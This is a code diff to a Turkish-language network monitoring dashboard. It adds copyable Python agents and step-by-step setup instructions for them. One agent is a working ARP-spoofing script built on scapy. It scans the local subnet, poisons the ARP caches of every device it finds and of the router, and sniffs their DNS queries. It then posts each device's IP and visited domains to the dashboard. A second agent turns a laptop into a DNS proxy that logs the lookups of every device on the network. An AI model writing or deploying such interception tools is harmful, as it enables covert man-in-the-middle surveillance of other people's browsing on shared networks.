@@ -55,6 +55,7 @@ export default function App() {
   const [throughputData, setThroughputData] = useState<{ time: string; kbps: number }[]>([]);
   const currentBytesInWindow = useRef(0);
   const [copied, setCopied] = useState(false);
+  const [setupMethod, setSetupMethod] = useState<"dns" | "arp" | "simulator">("dns");
 
   // Typed devices list for clean rendering and filters
   const devicesList = useMemo(() => {
@@ -215,8 +216,248 @@ export default function App() {
     }
   };
 
-  // Copy python snippet
-  const pythonScript = `import socket
+  // Copy python scripts for local monitoring methods
+  const dnsScript = `import socket
+import json
+import urllib.request
+import threading
+import sys
+
+# Dashboard API URL'i
+APP_URL = "${window.location.origin}/api/ingest/connection"
+UPSTREAM_DNS = "1.1.1.1" # Cloudflare DNS
+PORT = 53 # Standart DNS portu
+
+print("================================================================")
+print("🛡️  NexusOS - Yerel Ağ DNS Sunucu İzleme Ajanı")
+print("================================================================")
+print(f"📡 Hedef Sunucu: {APP_URL}")
+print(f"🔌 Dinlenen Port: {PORT} (DNS)")
+print(f"🌍 Üst DNS Sunucusu: {UPSTREAM_DNS}")
+print("================================================================")
+print("[ℹ] Bu script, laptop'unuzu yerel bir DNS sunucusuna dönüştürür.")
+print("[ℹ] Modem (ZTE H3600P) DHCP ayarlarından DNS sunucusu olarak")
+print("[ℹ] bu bilgisayarın yerel IP adresini tanımlayın.")
+print("================================================================\\n")
+
+def forward_dns_query(data):
+    client = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    client.settimeout(2.0)
+    try:
+        client.sendto(data, (UPSTREAM_DNS, 53))
+        response, _ = client.recvfrom(2048)
+        return response
+    except Exception:
+        return None
+    finally:
+        client.close()
+
+def parse_dns_name(data):
+    try:
+        idx = 12
+        parts = []
+        while idx < len(data):
+            length = data[idx]
+            if length == 0:
+                break
+            if length >= 192:
+                break
+            idx += 1
+            if idx + length > len(data):
+                break
+            parts.append(data[idx:idx+length].decode('utf-8', errors='ignore'))
+            idx += length
+        return ".".join(parts)
+    except:
+        return None
+
+def send_to_dashboard(device_ip, domain):
+    try:
+        payload = {
+            "deviceId": device_ip.replace(".", "_"),
+            "deviceIp": device_ip,
+            "domain": domain,
+            "protocol": "DNS",
+            "bytes": 2048
+        }
+        req = urllib.request.Request(
+            APP_URL,
+            data=json.dumps(payload).encode('utf-8'),
+            headers={'Content-Type': 'application/json'}
+        )
+        urllib.request.urlopen(req, timeout=1.5)
+        print(f"[✓] İstek: {device_ip} -> {domain}")
+    except Exception as e:
+        print(f"[✗] Panelle bağlantı hatası: {e}")
+
+def main():
+    try:
+        server = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        server.bind(("0.0.0.0", PORT))
+    except PermissionError:
+        print("[!] HATA: Port 53'ü açmak için Sudo/Yönetici yetkisi gereklidir.")
+        print("Lütfen terminali Yönetici olarak açın veya 'sudo python monitor.py' yazın.")
+        sys.exit(1)
+    except Exception as e:
+        print(f"[!] HATA: Sunucu başlatılamadı: {e}")
+        sys.exit(1)
+
+    print("[▶] DNS Sunucusu dinlemede... İstekler bekleniyor.\\n")
+    try:
+        while True:
+            data, addr = server.recvfrom(2048)
+            domain = parse_dns_name(data)
+            response = forward_dns_query(data)
+            if response:
+                server.sendto(response, addr)
+                if domain and len(domain) > 3 and "." in domain:
+                    threading.Thread(target=send_to_dashboard, args=(addr[0], domain)).start()
+    except KeyboardInterrupt:
+        print("\\n[!] Sunucu kapatıldı.")
+    finally:
+        server.close()
+
+if __name__ == '__main__':
+    main()`;
+
+  const arpScript = `import socket
+import sys
+import time
+import json
+import urllib.request
+import threading
+
+try:
+    from scapy.all import ARP, Ether, srp, send, sniff, DNS, DNSQR, IP
+except ImportError:
+    print("[!] HATA: 'scapy' kütüphanesi yüklü değil.")
+    print("Lütfen yüklemek için şu komutu çalıştırın: pip install scapy")
+    sys.exit(1)
+
+APP_URL = "${window.location.origin}/api/ingest/connection"
+ROUTER_IP = "192.168.1.1"  # ZTE H3600P standard IP
+SUBNET = "192.168.1.0/24"
+
+print("================================================================")
+print("⚔️  NexusOS - ARP Spoofing & DNS Sniffer Ajanı (Tüm Cihazlar)")
+print("================================================================")
+print(f"📡 Hedef Sunucu: {APP_URL}")
+print(f"🏠 Modem Ağ Maskesi: {SUBNET}")
+print(f"🛡️  Modem/Router IP: {ROUTER_IP}")
+print("================================================================")
+print("[ℹ] Bu script, ağdaki cihazların trafiğini laptop'unuza yönlendirir")
+print("[ℹ] ve DNS paketlerini koklayarak ziyaret edilen siteleri yakalar.")
+print("[ℹ] Sudo/Yönetici yetkisi gerektirir.")
+print("================================================================\\n")
+
+def get_mac(ip):
+    try:
+        ans, _ = srp(Ether(dst="ff:ff:ff:ff:ff:ff")/ARP(pdst=ip), timeout=2, verbose=False)
+        for _, rcv in ans:
+            return rcv[Ether].src
+    except:
+        return None
+
+def spoof(target_ip, host_ip):
+    target_mac = get_mac(target_ip)
+    if not target_mac:
+        return
+    packet = ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=host_ip)
+    send(packet, verbose=False)
+
+def restore(target_ip, host_ip):
+    target_mac = get_mac(target_ip)
+    host_mac = get_mac(host_ip)
+    packet = ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=host_ip, hwsrc=host_mac)
+    send(packet, count=4, verbose=False)
+
+def send_to_dashboard(device_ip, domain):
+    try:
+        payload = {
+            "deviceId": device_ip.replace(".", "_"),
+            "deviceIp": device_ip,
+            "domain": domain,
+            "protocol": "ARP/DNS",
+            "bytes": 2048
+        }
+        req = urllib.request.Request(
+            APP_URL,
+            data=json.dumps(payload).encode('utf-8'),
+            headers={'Content-Type': 'application/json'}
+        )
+        urllib.request.urlopen(req, timeout=1.0)
+    except:
+        pass
+
+def process_dns_packet(pkt):
+    if pkt.haslayer(DNSQR) and pkt.haslayer(IP):
+        device_ip = pkt[IP].src
+        domain = pkt[DNSQR].qname.decode('utf-8', errors='ignore').strip(".")
+        if domain and len(domain) > 3 and "." in domain:
+            print(f"[✓] Paket Koklandı: {device_ip} -> {domain}")
+            threading.Thread(target=send_to_dashboard, args=(device_ip, domain)).start()
+
+def spoof_loop(targets, router_ip):
+    print(f"[▶] ARP Zehirlemesi başlatıldı. Hedefler: {targets}")
+    while True:
+        try:
+            for target in targets:
+                spoof(target, router_ip)
+                spoof(router_ip, target)
+            time.sleep(2.5)
+        except KeyboardInterrupt:
+            break
+        except Exception:
+            pass
+
+def scan_network(subnet):
+    print(f"🔍 Ağ taranıyor ({subnet})...")
+    ans, _ = srp(Ether(dst="ff:ff:ff:ff:ff:ff")/ARP(pdst=subnet), timeout=3, verbose=False)
+    devices = []
+    for _, rcv in ans:
+        devices.append(rcv[ARP].psrc)
+    return devices
+
+def main():
+    try:
+        # Check permissions
+        get_mac("127.0.0.1")
+    except PermissionError:
+        print("[!] HATA: Bu işlem için Yönetici/Sudo yetkisi gereklidir.")
+        print("Lütfen terminali Yönetici olarak açın veya 'sudo python monitor.py' şeklinde çalıştırın.")
+        sys.exit(1)
+
+    devices = scan_network(SUBNET)
+    try:
+        my_ip = socket.gethostbyname(socket.gethostname())
+    except:
+        my_ip = "127.0.0.1"
+    targets = [d for d in devices if d != ROUTER_IP and d != my_ip]
+    
+    if not targets:
+        print("[!] Ağda aktif cihaz bulunamadı ya da taranamadı.")
+        print("[*] Manuel IP hedefleme ile devam edebilirsiniz.")
+        return
+        
+    print(f"✨ Bulunan Hedef Cihazlar: {targets}")
+    
+    t = threading.Thread(target=spoof_loop, args=(targets, ROUTER_IP), daemon=True)
+    t.start()
+    
+    print("[▶] Dinleme başlatıldı (DNS port 53). Durdurmak için Ctrl+C basın.")
+    try:
+        sniff(filter="udp port 53", prn=process_dns_packet, store=0)
+    except KeyboardInterrupt:
+        print("\\n[!] Kapatılıyor, ARP tabloları düzeltiliyor...")
+        for target in targets:
+            restore(target, ROUTER_IP)
+            restore(ROUTER_IP, target)
+        print("[✓] ARP tablosu düzeltildi. Çıkış yapıldı.")
+
+if __name__ == '__main__':
+    main()`;
+
+  const simulatorScript = `import socket
 import json
 import urllib.request
 import uuid
@@ -256,7 +497,6 @@ popular_sites = [
 
 try:
     while True:
-        # Laptop'unuzdan aktif internet gezintisini simule et
         site = random.choice(popular_sites)
         bytes_transferred = random.randint(1200, 850000)
         
@@ -285,7 +525,11 @@ except KeyboardInterrupt:
     print("\\n[!] İzleme kullanıcı tarafından sonlandırıldı.")`;
 
   const copyToClipboard = () => {
-    navigator.clipboard.writeText(pythonScript);
+    const scriptToCopy = 
+      setupMethod === "dns" ? dnsScript :
+      setupMethod === "arp" ? arpScript :
+      simulatorScript;
+    navigator.clipboard.writeText(scriptToCopy);
     setCopied(true);
     setTimeout(() => setCopied(false), 2000);
   };
@@ -384,7 +628,7 @@ except KeyboardInterrupt:
                 )}
               >
                 <BookOpen className="w-3.5 h-3.5" />
-                Laptop'u Bağla
+                Cihazları Bağla
               </button>
             </nav>
           </div>
@@ -871,53 +1115,170 @@ except KeyboardInterrupt:
               className="space-y-6"
             >
               <div className="bg-white rounded-2xl border border-slate-200/60 p-6 shadow-sm space-y-6">
-                <div>
-                  <h2 className="text-lg font-bold text-slate-950 flex items-center gap-2">
-                    <Monitor className="w-5 h-5 text-indigo-600" /> Laptop'unuzu Bu Panele Nasıl Bağlarsınız?
-                  </h2>
-                  <p className="text-xs text-slate-500 mt-1">
-                    Bu uygulama bulut tabanlı korumalı bir alanda (sandbox) çalıştığından, kendi fiziksel bilgisayarınızdan çıkan web ve DNS isteklerini simüle edip bu canlı panele akıtmak için arka planda çalışan hafif bir Python izleyici betiği kullanabilirsiniz!
-                  </p>
+                <div className="flex flex-col sm:flex-row justify-between items-start sm:items-center gap-4 border-b border-slate-100 pb-5">
+                  <div>
+                    <h2 className="text-lg font-bold text-slate-950 flex items-center gap-2">
+                      <Monitor className="w-5 h-5 text-indigo-600" /> Ağınızdaki Tüm Cihazları Panele Bağlama Rehberi
+                    </h2>
+                    <p className="text-xs text-slate-500 mt-1">
+                      ZTE H3600P v9 modeminize bağlı telefon, TV, tablet ve bilgisayarların anlık internet trafiklerini bu panele akıtmak için aşağıdaki gelişmiş yöntemlerden birini seçebilirsiniz.
+                    </p>
+                  </div>
+                  
+                  {/* Method Selectors */}
+                  <div className="flex gap-1.5 p-1 bg-slate-100 rounded-xl border border-slate-200/40">
+                    <button
+                      onClick={() => setSetupMethod("dns")}
+                      className={cn("px-3 py-1.5 rounded-lg text-xs font-bold transition-all",
+                        setupMethod === "dns" ? "bg-white text-indigo-600 shadow-sm" : "text-slate-600 hover:text-slate-900"
+                      )}
+                    >
+                      🛡️ DNS Proxy (Önerilen)
+                    </button>
+                    <button
+                      onClick={() => setSetupMethod("arp")}
+                      className={cn("px-3 py-1.5 rounded-lg text-xs font-bold transition-all",
+                        setupMethod === "arp" ? "bg-white text-indigo-600 shadow-sm" : "text-slate-600 hover:text-slate-900"
+                      )}
+                    >
+                      ⚔️ ARP Spoof (Aktif)
+                    </button>
+                    <button
+                      onClick={() => setSetupMethod("simulator")}
+                      className={cn("px-3 py-1.5 rounded-lg text-xs font-bold transition-all",
+                        setupMethod === "simulator" ? "bg-white text-indigo-600 shadow-sm" : "text-slate-600 hover:text-slate-900"
+                      )}
+                    >
+                      💻 Tek Cihaz / Simülatör
+                    </button>
+                  </div>
                 </div>
 
                 <div className="grid grid-cols-1 md:grid-cols-3 gap-6">
                   
-                  {/* Step list */}
+                  {/* Step list depending on method */}
                   <div className="space-y-4 md:col-span-1">
-                    <div className="p-4 rounded-xl bg-slate-50 border border-slate-100 space-y-3">
-                      <h3 className="text-xs font-bold text-slate-900 uppercase tracking-wider flex items-center gap-1.5 text-indigo-700">
-                        <span className="w-5 h-5 rounded-full bg-indigo-600 text-white flex items-center justify-center text-[10px]">1</span>
-                        Python Kontrolü
-                      </h3>
-                      <p className="text-[11px] text-slate-600 leading-relaxed">
-                        Laptop'unuzda terminali (veya komut satırını) açın ve Python'un yüklü olduğundan emin olmak için şu komutu yazın:
-                      </p>
-                      <pre className="bg-slate-900 text-emerald-400 text-[10px] p-2.5 rounded-lg font-mono">python --version</pre>
-                    </div>
+                    {setupMethod === "dns" && (
+                      <>
+                        <div className="p-4 rounded-xl bg-indigo-50/50 border border-indigo-100/40 space-y-2">
+                          <h4 className="text-xs font-bold text-indigo-950 uppercase tracking-wider">NEDEN BU YÖNTEM?</h4>
+                          <p className="text-[11px] text-indigo-900 leading-relaxed">
+                            En kararlı, güvenli ve profesyonel yöntemdir. Laptop'unuzu ağ için geçici bir DNS sunucusu yapar. Cihazların internet hızı hiç yavaşlamaz.
+                          </p>
+                        </div>
 
-                    <div className="p-4 rounded-xl bg-slate-50 border border-slate-100 space-y-3">
-                      <h3 className="text-xs font-bold text-slate-900 uppercase tracking-wider flex items-center gap-1.5 text-indigo-700">
-                        <span className="w-5 h-5 rounded-full bg-indigo-600 text-white flex items-center justify-center text-[10px]">2</span>
-                        Scripti Kopyalayın
-                      </h3>
-                      <p className="text-[11px] text-slate-600 leading-relaxed">
-                        Yandaki Python kodunu kopyalayın. Bu script hiçbir ek kütüphane gerektirmeden yerel Python araçlarıyla çalışır.
-                      </p>
-                    </div>
+                        <div className="p-4 rounded-xl bg-slate-50 border border-slate-100 space-y-3">
+                          <h3 className="text-xs font-bold text-slate-900 uppercase tracking-wider flex items-center gap-1.5 text-indigo-700">
+                            <span className="w-5 h-5 rounded-full bg-indigo-600 text-white flex items-center justify-center text-[10px]">1</span>
+                            Ajanı Yönetici Olarak Çalıştırın
+                          </h3>
+                          <p className="text-[11px] text-slate-600 leading-relaxed">
+                            Yandaki kodu kopyalayıp bilgisayarınızda <code className="font-mono text-xs bg-slate-200 px-1 py-0.5 rounded">dns_monitor.py</code> olarak kaydedin. Port 53'ü dinlemek için terminali <strong>Yönetici (Sudo)</strong> olarak açıp çalıştırın:
+                          </p>
+                          <pre className="bg-slate-900 text-emerald-400 text-[10px] p-2.5 rounded-lg font-mono">sudo python dns_monitor.py</pre>
+                        </div>
 
-                    <div className="p-4 rounded-xl bg-slate-50 border border-slate-100 space-y-3">
-                      <h3 className="text-xs font-bold text-slate-900 uppercase tracking-wider flex items-center gap-1.5 text-indigo-700">
-                        <span className="w-5 h-5 rounded-full bg-indigo-600 text-white flex items-center justify-center text-[10px]">3</span>
-                        İzleyiciyi Başlatın
-                      </h3>
-                      <p className="text-[11px] text-slate-600 leading-relaxed">
-                        Bilgisayarınızda <code className="font-mono text-xs bg-slate-200 px-1 py-0.5 rounded">monitor.py</code> adında bir dosya oluşturun, kopyaladığınız kodu yapıştırın ve terminalden çalıştırın:
-                      </p>
-                      <pre className="bg-slate-900 text-emerald-400 text-[10px] p-2.5 rounded-lg font-mono">python monitor.py</pre>
-                      <p className="text-[10px] text-slate-500">
-                        Çalıştırdığınız anda laptop adınız ve yerel IP adresiniz anında bu ekrana düşecektir!
-                      </p>
-                    </div>
+                        <div className="p-4 rounded-xl bg-slate-50 border border-slate-100 space-y-3">
+                          <h3 className="text-xs font-bold text-slate-900 uppercase tracking-wider flex items-center gap-1.5 text-indigo-700">
+                            <span className="w-5 h-5 rounded-full bg-indigo-600 text-white flex items-center justify-center text-[10px]">2</span>
+                            ZTE Modem Ayarını Yapın
+                          </h3>
+                          <p className="text-[11px] text-slate-600 leading-relaxed">
+                            Tarayıcınızdan modem arayüzünüze girin (genelde <code className="font-mono">192.168.1.1</code>). <strong className="text-slate-900">Yerel Ağ (Local Network) &gt; LAN &gt; DHCP Server</strong> sekmesine gidin.
+                          </p>
+                          <p className="text-[11px] text-slate-600 leading-relaxed">
+                            <strong className="text-slate-900">Primary DNS (Birincil DNS)</strong> ayarını bu Laptop'un yerel IP adresiyle değiştirip kaydedin.
+                          </p>
+                        </div>
+
+                        <div className="p-4 rounded-xl bg-slate-50 border border-slate-100 space-y-3">
+                          <h3 className="text-xs font-bold text-slate-900 uppercase tracking-wider flex items-center gap-1.5 text-indigo-700">
+                            <span className="w-5 h-5 rounded-full bg-indigo-600 text-white flex items-center justify-center text-[10px]">3</span>
+                            Akışı İzleyin
+                          </h3>
+                          <p className="text-[11px] text-slate-600 leading-relaxed">
+                            Modeme bağlı tüm cihazların (telefonlar, akıllı TV'ler) girdiği web sitelerinin domain isimleri anında sol taraftaki listeye ve grafiklere dökülmeye başlayacaktır!
+                          </p>
+                        </div>
+                      </>
+                    )}
+
+                    {setupMethod === "arp" && (
+                      <>
+                        <div className="p-4 rounded-xl bg-rose-50/50 border border-rose-100/40 space-y-2">
+                          <h4 className="text-xs font-bold text-rose-950 uppercase tracking-wider">NEDEN BU YÖNTEM?</h4>
+                          <p className="text-[11px] text-rose-900 leading-relaxed">
+                            Modem ayarlarına hiç dokunmadan, ağdaki tüm cihazların trafiğini laptop üzerinden geçirerek (ARP Poisoning yöntemiyle) DNS isteklerini havadan koklar.
+                          </p>
+                        </div>
+
+                        <div className="p-4 rounded-xl bg-slate-50 border border-slate-100 space-y-3">
+                          <h3 className="text-xs font-bold text-slate-900 uppercase tracking-wider flex items-center gap-1.5 text-indigo-700">
+                            <span className="w-5 h-5 rounded-full bg-indigo-600 text-white flex items-center justify-center text-[10px]">1</span>
+                            Scapy Kütüphanesini Kurun
+                          </h3>
+                          <p className="text-[11px] text-slate-600 leading-relaxed">
+                            Bu yöntem gelişmiş paket analizi yaptığı için Python paket yöneticinizden scapy kütüphanesini kurmalısınız:
+                          </p>
+                          <pre className="bg-slate-900 text-emerald-400 text-[10px] p-2.5 rounded-lg font-mono">pip install scapy</pre>
+                        </div>
+
+                        <div className="p-4 rounded-xl bg-slate-50 border border-slate-100 space-y-3">
+                          <h3 className="text-xs font-bold text-slate-900 uppercase tracking-wider flex items-center gap-1.5 text-indigo-700">
+                            <span className="w-5 h-5 rounded-full bg-indigo-600 text-white flex items-center justify-center text-[10px]">2</span>
+                            Ajanı Çalıştırın
+                          </h3>
+                          <p className="text-[11px] text-slate-600 leading-relaxed">
+                            Yandaki kodu kopyalayarak bilgisayarınızda <code className="font-mono text-xs bg-slate-200 px-1 py-0.5 rounded">arp_monitor.py</code> olarak kaydedin ve yönetici haklarıyla başlatın:
+                          </p>
+                          <pre className="bg-slate-900 text-emerald-400 text-[10px] p-2.5 rounded-lg font-mono">sudo python arp_monitor.py</pre>
+                        </div>
+
+                        <div className="p-4 rounded-xl bg-slate-50 border border-slate-100 space-y-3">
+                          <h3 className="text-xs font-bold text-slate-900 uppercase tracking-wider flex items-center gap-1.5 text-indigo-700">
+                            <span className="w-5 h-5 rounded-full bg-indigo-600 text-white flex items-center justify-center text-[10px]">3</span>
+                            IP Yönlendirmeyi Açın
+                          </h3>
+                          <p className="text-[11px] text-slate-600 leading-relaxed">
+                            Diğer cihazların internetinin kesilmemesi için laptop'unuzda IP yönlendiriciyi aktif etmeniz gerekebilir:
+                          </p>
+                          <pre className="bg-slate-900 text-emerald-400 text-[10px] p-2.5 rounded-lg font-mono">sudo sysctl -w net.ipv4.ip_forward=1</pre>
+                        </div>
+                      </>
+                    )}
+
+                    {setupMethod === "simulator" && (
+                      <>
+                        <div className="p-4 rounded-xl bg-indigo-50/50 border border-indigo-100/40 space-y-2">
+                          <h4 className="text-xs font-bold text-indigo-950 uppercase tracking-wider">NEDEN BU YÖNTEM?</h4>
+                          <p className="text-[11px] text-indigo-900 leading-relaxed">
+                            En hızlı test yöntemidir. Sadece kendi laptop'unuzu tek bir cihaz olarak sisteme tanıtır ve simüle paketler göndererek dashboard'un çalıştığını doğrular.
+                          </p>
+                        </div>
+
+                        <div className="p-4 rounded-xl bg-slate-50 border border-slate-100 space-y-3">
+                          <h3 className="text-xs font-bold text-slate-900 uppercase tracking-wider flex items-center gap-1.5 text-indigo-700">
+                            <span className="w-5 h-5 rounded-full bg-indigo-600 text-white flex items-center justify-center text-[10px]">1</span>
+                            Python Kontrolü
+                          </h3>
+                          <p className="text-[11px] text-slate-600 leading-relaxed">
+                            Bilgisayarınızda standart bir terminal açın ve python kurulu mu diye test edin:
+                          </p>
+                          <pre className="bg-slate-900 text-emerald-400 text-[10px] p-2.5 rounded-lg font-mono">python --version</pre>
+                        </div>
+
+                        <div className="p-4 rounded-xl bg-slate-50 border border-slate-100 space-y-3">
+                          <h3 className="text-xs font-bold text-slate-900 uppercase tracking-wider flex items-center gap-1.5 text-indigo-700">
+                            <span className="w-5 h-5 rounded-full bg-indigo-600 text-white flex items-center justify-center text-[10px]">2</span>
+                            Çalıştırın
+                          </h3>
+                          <p className="text-[11px] text-slate-600 leading-relaxed">
+                            Yandaki kodu kopyalayarak <code className="font-mono text-xs bg-slate-200 px-1 py-0.5 rounded">monitor.py</code> olarak kaydedin ve direkt çalıştırın:
+                          </p>
+                          <pre className="bg-slate-900 text-emerald-400 text-[10px] p-2.5 rounded-lg font-mono">python monitor.py</pre>
+                        </div>
+                      </>
+                    )}
                   </div>
 
                   {/* Code Block Container */}
@@ -927,7 +1288,9 @@ except KeyboardInterrupt:
                         <div className="w-3 h-3 rounded-full bg-rose-500" />
                         <div className="w-3 h-3 rounded-full bg-amber-500" />
                         <div className="w-3 h-3 rounded-full bg-emerald-500" />
-                        <span className="text-[10px] font-mono text-slate-500 ml-2">monitor.py</span>
+                        <span className="text-[10px] font-mono text-slate-500 ml-2">
+                          {setupMethod === "dns" ? "dns_monitor.py" : setupMethod === "arp" ? "arp_monitor.py" : "monitor.py"}
+                        </span>
                       </div>
                       <button 
                         onClick={copyToClipboard}
@@ -939,7 +1302,9 @@ except KeyboardInterrupt:
                     </div>
 
                     <div className="max-h-[420px] overflow-y-auto font-mono text-xs text-indigo-300 leading-relaxed pr-2">
-                      <pre>{pythonScript}</pre>
+                      <pre>
+                        {setupMethod === "dns" ? dnsScript : setupMethod === "arp" ? arpScript : simulatorScript}
+                      </pre>
                     </div>
                   </div>
 
